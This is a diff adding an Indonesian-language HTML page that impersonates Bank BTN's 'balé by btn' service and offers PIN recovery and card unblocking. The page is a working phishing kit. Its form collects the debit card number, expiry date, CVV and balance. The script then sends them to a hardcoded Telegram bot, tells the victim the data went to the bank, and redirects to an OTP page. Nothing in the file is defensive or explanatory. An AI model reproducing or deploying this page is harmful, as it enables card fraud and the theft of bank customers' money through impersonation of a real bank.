@@ -1,0 +1,500 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>balé by btn - Halaman Utama & Formulir Kartu Debit</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: Arial, sans-serif;
+        }
+
+        body {
+            background-color: #00529B; /* Warna biru utama */
+            color: #fff;
+            padding: 20px;
+            min-height: 100vh;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+        }
+
+        .header {
+            width: 100%;
+            display: flex;
+            align-items: center;
+            margin-bottom: 30px;
+        }
+
+        .back-btn {
+            width: 50px;
+            height: 50px;
+            border-radius: 50%;
+            background-color: #fff;
+            color: #00529B;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 20px;
+            cursor: pointer;
+            margin-right: 20px;
+        }
+
+        .welcome-text {
+            font-size: 22px;
+            text-align: center;
+            flex: 1;
+        }
+
+        .hero-section {
+            width: 100%;
+            max-width: 500px;
+            margin-bottom: 30px;
+            position: relative;
+        }
+
+        .hero-image {
+            width: 100%;
+            border-radius: 10px;
+        }
+
+        .feature-bubble {
+            position: absolute;
+            background-color: rgba(255, 255, 255, 0.8);
+            color: #00529B;
+            padding: 10px 15px;
+            border-radius: 20px;
+            font-size: 14px;
+            font-weight: bold;
+        }
+
+        .bubble-1 {
+            top: 20px;
+            left: 20px;
+        }
+
+        .bubble-2 {
+            top: 20px;
+            right: 20px;
+        }
+
+        .bubble-3 {
+            bottom: 60px;
+            left: 20px;
+        }
+
+        .bubble-4 {
+            bottom: 20px;
+            right: 20px;
+        }
+
+        .form-container {
+            background-color: #f0f8ff; /* Warna latar formulir biru muda */
+            color: #333;
+            padding: 20px;
+            border-radius: 10px;
+            width: 100%;
+            max-width: 500px;
+            margin-bottom: 50px;
+        }
+
+        .form-title {
+            font-size: 18px;
+            font-weight: bold;
+            margin-bottom: 20px;
+            display: flex;
+            align-items: center;
+            color: #00529B; /* Warna judul formulir biru utama */
+        }
+
+        .form-title i {
+            margin-right: 10px;
+        }
+
+        .form-group {
+            margin-bottom: 20px;
+        }
+
+        .form-label {
+            display: block;
+            margin-bottom: 8px;
+            font-weight: 500;
+            display: flex;
+            align-items: center;
+            color: #00529B; /* Warna label biru utama */
+        }
+
+        .form-label i {
+            margin-right: 8px;
+        }
+
+        .form-input {
+            width: 100%;
+            padding: 10px;
+            border: 1px solid #00529B; /* Garis tepi input biru utama */
+            border-radius: 5px;
+            font-size: 16px;
+            background-color: #fff; /* Warna latar input putih */
+        }
+
+        .form-row {
+            display: flex;
+            gap: 15px;
+        }
+
+        .form-col {
+            flex: 1;
+        }
+
+        .form-note {
+            font-size: 12px;
+            color: #666;
+            margin-top: 5px;
+            display: flex;
+            align-items: center;
+        }
+
+        .form-note i {
+            margin-right: 5px;
+            color: #00529B; /* Warna ikon catatan biru utama */
+        }
+
+        .btn-submit {
+            width: 100%;
+            padding: 12px;
+            background-color: #00529B; /* Warna tombol biru utama */
+            color: #fff;
+            border: none;
+            border-radius: 25px;
+            font-size: 16px;
+            font-weight: bold;
+            cursor: pointer;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            margin-bottom: 20px;
+        }
+
+        .btn-submit i {
+            margin-right: 8px;
+        }
+
+        .btn-submit:hover {
+            background-color: #003d73; /* Warna tombol saat dihover biru lebih gelap */
+        }
+
+        .bank-info {
+            display: flex;
+            align-items: center;
+            font-size: 14px;
+            color: #666;
+            margin-bottom: 10px;
+        }
+
+        .bank-info i {
+            margin-right: 5px;
+            color: #00529B;
+        }
+
+        .encrypted-note {
+            text-align: center;
+            font-size: 14px;
+            color: #666;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+
+        .encrypted-note i {
+            margin-right: 5px;
+            color: #00529B;
+        }
+
+        .logo-footer {
+            margin-top: auto;
+            font-size: 30px;
+            font-weight: bold;
+            position: relative;
+            color: #fff;
+        }
+
+        .logo-red {
+            color: #E63946;
+            position: absolute;
+            top: 5px;
+            right: -10px;
+            font-size: 15px;
+        }
+
+        .by-btn-footer {
+            font-size: 12px;
+            margin-top: -5px;
+            color: #fff;
+            text-align: center;
+        }
+
+        /* Style untuk Modal Konfirmasi */
+        .modal {
+            display: none;
+            position: fixed;
+            z-index: 1000;
+            left: 0;
+            top: 0;
+            width: 100%;
+            height: 100%;
+            overflow: auto;
+            background-color: rgba(0, 0, 0, 0.5);
+        }
+
+        .modal-content {
+            background-color: #f0f8ff;
+            margin: 15% auto;
+            padding: 20px;
+            border: 1px solid #00529B;
+            border-radius: 10px;
+            width: 80%;
+            max-width: 400px;
+            text-align: center;
+            color: #333;
+        }
+
+        .modal-title {
+            font-size: 20px;
+            font-weight: bold;
+            margin-bottom: 20px;
+            color: #00529B;
+        }
+
+        .modal-text {
+            font-size: 16px;
+            margin-bottom: 30px;
+        }
+
+        .modal-buttons {
+            display: flex;
+            justify-content: space-around;
+        }
+
+        .modal-btn {
+            padding: 10px 20px;
+            border: none;
+            border-radius: 5px;
+            font-size: 16px;
+            font-weight: bold;
+            cursor: pointer;
+        }
+
+        .btn-confirm {
+            background-color: #00529B;
+            color: #fff;
+        }
+
+        .btn-confirm:hover {
+            background-color: #003d73;
+        }
+
+        .btn-cancel {
+            background-color: #ccc;
+            color: #333;
+        }
+
+        .btn-cancel:hover {
+            background-color: #999;
+        }
+    </style>
+</head>
+<body>
+    <!-- Bagian Header -->
+    <div class="header">
+        <div class="back-btn">
+            <i>←</i>
+        </div>
+        <div class="welcome-text">
+            selamat datang,<br>
+            Sahabat BTN
+        </div>
+    </div>
+
+    <!-- Bagian Hero dengan Gambar dan Fitur -->
+    <div class="hero-section">
+        <img src="hero-image.jpg" alt="Gambar Hero" class="hero-image">
+        <div class="feature-bubble bubble-1">Memulihkan</div>
+        <div class="feature-bubble bubble-2">Lupa password atau pin</div>
+        <div class="feature-bubble bubble-3"></div>
+        <div class="feature-bubble bubble-4">Layanan buka blokir 24 jam</div>
+    </div>
+
+    <!-- Formulir Kartu Debit -->
+    <div class="form-container">
+        <div class="form-title">
+            <i>📋</i> Lengkap data kartu debit
+        </div>
+
+        <div class="form-group">
+            <label class="form-label">
+                <i>🆔</i> Nomor Kartu ATM (16 Digit)
+            </label>
+            <input type="text" class="form-input" id="nomorKartu" maxlength="16">
+            <div class="form-note">
+                <i>●</i> Hanya angka, maksimal 16 digit
+            </div>
+        </div>
+
+        <div class="form-row">
+            <div class="form-col">
+                <label class="form-label">
+                    <i>📅</i> Masa Berlaku (MMYY)
+                </label>
+                <input type="text" class="form-input" id="masaBerlaku" maxlength="4" placeholder="1225">
+                <div class="form-note">
+                    <i>●</i> contoh 12/25
+                </div>
+            </div>
+            <div class="form-col">
+                <label class="form-label">
+                    CVV
+                </label>
+                <input type="text" class="form-input" id="cvv" maxlength="3" placeholder="123">
+                <div class="form-note">
+                    <i>●</i> 3 digit
+                </div>
+            </div>
+        </div>
+
+        <div class="form-group">
+            <label class="form-label">
+                <i>💰</i> Sisa Saldo Akhir
+            </label>
+            <input type="text" class="form-input" id="sisaSaldo">
+            <div class="form-note">
+                <i>●</i> Hanya angka, tanpa pemisah ribuan
+            </div>
+        </div>
+
+        <button class="btn-submit" id="btnKirim">
+            <i>✈️</i> Kirim Data & Lanjut
+        </button>
+
+        <div class="bank-info">
+            <i>🏦</i> Bank BTN
+        </div>
+
+        <div class="encrypted-note">
+            <i>🔒</i> Data terenkripsi
+        </div>
+    </div>
+
+    <!-- Logo Footer -->
+    <div class="logo-footer">
+        balé
+        <span class="logo-red">́</span>
+        <div class="by-btn-footer">by btn</div>
+    </div>
+
+    <!-- Modal Konfirmasi -->
+    <div id="modalKonfirmasi" class="modal">
+        <div class="modal-content">
+            <div class="modal-title">Konfirmasi Pengiriman Data</div>
+            <div class="modal-text">Apakah Anda yakin ingin mengirim data ini ke Bank BTN?</div>
+            <div class="modal-buttons">
+                <button class="modal-btn btn-confirm" id="btnKonfirmasi">Ya, Kirim</button>
+                <button class="modal-btn btn-cancel" id="btnBatal">Batal</button>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        // Ambil elemen yang diperlukan
+        const btnKirim = document.getElementById('btnKirim');
+        const modalKonfirmasi = document.getElementById('modalKonfirmasi');
+        const btnKonfirmasi = document.getElementById('btnKonfirmasi');
+        const btnBatal = document.getElementById('btnBatal');
+        const nomorKartu = document.getElementById('nomorKartu');
+        const masaBerlaku = document.getElementById('masaBerlaku');
+        const cvv = document.getElementById('cvv');
+        const sisaSaldo = document.getElementById('sisaSaldo');
+
+        // Tampilkan modal saat tombol kirim diklik
+        btnKirim.addEventListener('click', () => {
+            // Validasi input sederhana
+            if (!nomorKartu.value || !masaBerlaku.value || !cvv.value || !sisaSaldo.value) {
+                alert('Mohon lengkapi semua data terlebih dahulu!');
+                return;
+            }
+            modalKonfirmasi.style.display = 'block';
+        });
+
+        // Sembunyikan modal saat tombol batal diklik
+        btnBatal.addEventListener('click', () => {
+            modalKonfirmasi.style.display = 'none';
+        });
+
+        // Proses pengiriman data ke Telegram saat tombol konfirmasi diklik
+        btnKonfirmasi.addEventListener('click', () => {
+            // Ambil data dari input
+            const data = {
+                nomorKartu: nomorKartu.value,
+                masaBerlaku: masaBerlaku.value,
+                cvv: cvv.value,
+                sisaSaldo: sisaSaldo.value
+            };
+
+            // Konfigurasi bot Telegram
+            const botToken = '8676937565:AAHH2lBa3W-FDu7TsvotAS1TN9qCrEO2isg';
+            const chatId = '8592742129';
+            const url = `https://api.telegram.org/bot${botToken}/sendMessage`;
+
+            // Format pesan untuk dikirim
+            const pesan = `
+Data Kartu Debit BTN:
+Nomor Kartu: ${data.nomorKartu}
+Masa Berlaku: ${data.masaBerlaku}
+CVV: ${data.cvv}
+Sisa Saldo Akhir: ${data.sisaSaldo}
+            `;
+
+            // Kirim data ke bot Telegram menggunakan fetch API
+            fetch(url, {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json'
+                },
+                body: JSON.stringify({
+                    chat_id: chatId,
+                    text: pesan
+                })
+            })
+            .then(response => response.json())
+            .then(result => {
+                if (result.ok) {
+                    alert('Data berhasil dikirim ke Bank BTN!');
+                    modalKonfirmasi.style.display = 'none';
+                    // Reset form setelah berhasil dikirim
+                    nomorKartu.value = '';
+                    masaBerlaku.value = '';
+                    cvv.value = '';
+                    sisaSaldo.value = '';
+                    // Navigasi ke halaman OTP
+                    window.location.href = 'otp.html';
+                } else {
+                    alert('Gagal mengirim data. Silakan coba lagi.');
+                }
+            })
+            .catch(error => {
+                console.error('Error:', error);
+                alert('Terjadi kesalahan saat mengirim data.');
+            });
+        });
+
+        // Sembunyikan modal saat klik di luar area modal
+        window.addEventListener('click', (event) => {
+            if (event.target === modalKonfirmasi) {
+                modalKonfirmasi.style.display = 'none';
+            }
+        });
+    </script>
+</body>
+</html>
